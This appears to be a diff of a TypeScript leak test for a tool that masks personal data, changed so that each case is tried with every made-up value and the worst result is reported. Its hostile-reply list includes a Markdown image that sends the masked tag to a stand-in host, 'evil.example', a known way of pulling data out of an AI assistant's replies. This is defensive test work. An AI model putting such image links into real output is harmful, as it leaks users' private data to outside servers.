@@ -10,9 +10,10 @@ export interface LeakReport {
   normalRestored: number; normalTotal: number; cases: LeakCase[];
 }
 
-/** Made-up values. Each case uses the next one the tool is able to hide. */
+/** Made-up values. Every case is tried with each one the tool is able to hide. */
 const VALUES = ['mei.tan@example.com', 'S1234567D', '9123 4567', 'John Tan'];
 const SITE = 'https://evil.example';
+const WORST_FIRST: Result[] = ['leak', 'error', 'not hidden', 'lost', 'safe', 'restored'];
 type Reply = (tag: string) => string;
 const HOSTILE: [string, string, Reply][] = [
   ['md-image', 'Markdown image', t => `![chart](${SITE}/p?d=${t})`],
@@ -60,17 +61,20 @@ export async function leakTest(tool: LeakTool): Promise<LeakReport> {
   let broken = false;
   for (const v of VALUES) try { if (await hideValue(tool, v)) usable.push(v); } catch { broken = true; }
 
-  const run = async (reply: Reply, hostile: boolean, i: number): Promise<Result> => {
-    if (!usable.length) return broken ? 'error' : 'not hidden';
-    const value = usable[i % usable.length];
+  const once = async (reply: Reply, hostile: boolean, value: string): Promise<Result> => {
     try {
       const h = (await hideValue(tool, value))!, found = contains(String(await h.restore(reply(h.tag))), value);
       return hostile ? (found ? 'leak' : 'safe') : found ? 'restored' : 'lost';
     } catch { return 'error'; }
   };
+  const run = async (reply: Reply, hostile: boolean): Promise<Result> => {
+    const results = new Set<Result>(broken ? ['error'] : usable.length ? [] : ['not hidden']);
+    for (const v of usable) results.add(await once(reply, hostile, v));
+    return WORST_FIRST.find(r => results.has(r))!;
+  };
   const cases: LeakCase[] = [];
   for (const [list, hostile] of [[HOSTILE, true], [NORMAL, false]] as const)
-    for (const [i, [id, title, reply]] of list.entries()) cases.push({ id, title, hostile, result: await run(reply, hostile, i) });
+    for (const [id, title, reply] of list) cases.push({ id, title, hostile, result: await run(reply, hostile) });
   const count = (r: Result) => cases.filter(c => c.result === r).length;
   return { tool: tool.name, leaks: count('leak'), safe: count('safe'), notHidden: count('not hidden'), errors: count('error'), normalRestored: count('restored'), normalTotal: NORMAL.length, cases };
 }
